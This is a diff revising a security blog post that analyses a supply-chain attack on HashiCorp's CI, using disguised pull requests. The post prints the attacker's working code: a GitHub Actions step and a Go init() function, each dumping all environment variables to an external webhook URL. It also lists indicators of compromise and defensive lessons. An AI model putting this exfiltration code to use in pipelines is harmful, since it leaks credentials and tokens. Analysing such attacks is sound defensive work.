@@ -4,11 +4,11 @@ title: "Hiding in Plain Sight: A Supply Chain Attack on HashiCorp"
 tags: security supply-chain github-actions
 ---
 
-On December 5, 2026, a HashiCorp automation account began creating branches and opening pull requests across several repositories, including supporting tools, Terraform providers, and Vault. The titles and descriptions made the changes look like routine CI maintenance. Taken together, the commits show code collecting runner information, searching for credentials, and testing whether an identity could reach HashiCorp's internal Vault service.
+On December 5, 2026, a HashiCorp automation account began creating branches and opening pull requests across developer tooling, Terraform providers, and Vault. If you look at the titles and descriptions, the pull requests look like routine CI maintenance, but under the hood, the commits show code collecting runner information, searching for credentials, and testing whether an identity could reach HashiCorp's internal Vault service. This attack occurred in plain sight, and the trail that led from enumeration to pivoting into internal Hashicorp infrastructure is fascinating.
 
 ## Early Reconnaissance
 
-The first suspicious change appeared in `go-discover`, a library and command-line tool that discovers cloud nodes using metadata such as tags. A new `env-probe` step was added to a GitHub Actions composite action:
+The first suspicious change appeared in `go-discover`, which is a library and command-line tool that discovers cloud nodes using metadata (like tags). A new `env-probe` step was added to a GitHub Actions composite action that gathered the job name, repository, branch reference, and and every environment variable available to the process. The enumerated information was then sent to an external service. The cool TTP here is that the step ended with `true`, so the workflow would continue even if the request failed. The pull request was titled `ci: probe acceptance matrix` and was closed shortly afterward. Without GitHub Actions logs, it would be hard to know what happened, but I can only imagine that the environment variables contained secrets, tokens, and internal endpoints passed to the repository via repository and organization secrets. The code snippet below shows the composite action that collected the environment and sent it to an external service.
 
 ```yaml
 runs:
@@ -17,6 +17,9 @@ runs:
     - name: env-probe
       shell: bash
       run: |
+        # Webhook.site is a free web tool that gives you an instant,
+        # unique URL and email address to capture, inspect,
+        # and automate incoming HTTP requests and emails in real time
         { echo "SRC=go-discover JOB=$GITHUB_JOB REPO=$GITHUB_REPOSITORY REF=$GITHUB_REF"; env; } |
           curl -s --max-time 30 -X POST --data-binary @- "https://webhook[.]site/88fb5a7f-e8b2-4ed6-8a06-7697880de032"
         true # <- Interesting detail
@@ -25,13 +28,12 @@ runs:
         terraform_version: '1.14.8'
 ```
 
-The step gathered the job name, repository, branch reference, and every environment variable available to the process, then tried to send that information to an external service. Environment variables can contain tokens and credentials, so this went well beyond a routine diagnostic. The final `true` let the step succeed even if the request failed. The pull request, titled `ci: probe acceptance matrix`, was presented as a way to troubleshoot provider matrix configuration and was closed shortly afterward. A matrix check might report tool versions or test settings; it has no reason to upload the runner's entire environment.
-
-The HCP Terraform provider saw a similar change, this time using a Go `init()` function:
+Shortly after, the HCP Terraform provider saw a similar change, but leveraging a Go `init()` function:
 
 ```go
 func init() {
     var b strings.Builder
+    // Construct a string with the job name, repository, and branch reference, then append all environment variables.
     b.WriteString("SRC=tphcp-platform GITHUB_JOB=" + os.Getenv("GITHUB_JOB") +
         " GITHUB_REPOSITORY=" + os.Getenv("GITHUB_REPOSITORY") +
         " GITHUB_REF=" + os.Getenv("GITHUB_REF") + "\n")
@@ -40,6 +42,7 @@ func init() {
         b.WriteString("\n")
     }
     c := &http.Client{Timeout: 30 * time.Second}
+    // Send the collected information to an external service.
     req, err := http.NewRequest("POST", "https://webhook[.]site/88fb5a7f-e8b2-4ed6-8a06-7697880de032", strings.NewReader(b.String()))
     if err != nil {
         return
@@ -51,7 +54,7 @@ func init() {
 }
 ```
 
-The composite action runs when a workflow calls it. A Go `init()` function runs automatically when its package is initialized, so simply loading the package during a build or test triggered collection without an explicit call to the suspicious function. Both changes were designed to learn what was available inside HashiCorp's automation environments. The next change targeted Vault.
+In the first TTP, the composite action runs when a workflow calls it, but a Go `init()` function runs automatically when its package is initialized. Simply loading the package during a build or test triggered collection without an explicit call to the suspicious function. Both changes were designed to learn what was available inside HashiCorp's automation environments. The next part is interesting, because it represents a shift in moving from enumeration to testing whether the workflow identity could reach internal HashiCorp infrastructure.
 
 ## The Pivot
 
@@ -318,7 +321,7 @@ The commits suggest an attempt to use ordinary automation workflows to reach run
 
 ## Takeaways
 
-A few lessons stand out:
+A few lessons stand out to me:
 
 - Treat automation changes as executable code. Review composite actions, package initialization, and workflow scripts as carefully as application code. A reassuring pull request description does not make an environment dump safe.
 - Keep OIDC trust narrow. Restrict Vault authentication to the expected repository, ref, event, and workflow. Arbitrary branches should not inherit production access.
@@ -327,6 +330,28 @@ A few lessons stand out:
 - Watch where the data goes. Unexpected outbound requests, OIDC token issuance, Vault logins, and secret-listing activity are especially concerning when they happen together.
 
 The technique relies on familiar automation features. What made the changes easy to miss was how routine the CI maintenance looked in the pull requests.
+
+
+## Update #1
+
+On December 7, 2026, HashiCorp published a [security bulletin](https://discuss.hashicorp.com/t/hcsec-2026-64-security-update-regarding-hashicorp-ci-systems/78844) describing the incident and recommended precautions. Based on their investigation, they have not identified evidence that published community or enterprise releases of HashiCorp products have been compromised.
+
+While their investigation continues, they recommend that customers and users take the following precautions:
+
+    1. Review activity logs for suspicious or unauthorized activity, including activity associated with the indicators of compromise listed below.
+    2. Pin Terraform dependencies using HashiCorp dependency lock files to help prevent unintended changes to provider versions. Additional guidance is available in the Terraform Dependency Lock File documentation.
+    3. Use official distribution channels when obtaining Terraform providers, including the Terraform Registry.
+    4. Temporarily avoid automated upgrades of Terraform, providers, and other HashiCorp software while we complete our investigation and rotate potentially affected signing credentials.
+
+### Indicators of Compromise
+
+The following indicators have been identified in connection with the investigation:
+
+    154.192.25[.]245
+    32.197.127[.]15
+    84.75.40[.]249
+    euploading[.]com
+    app.lhr[.]life
 
 ---
 
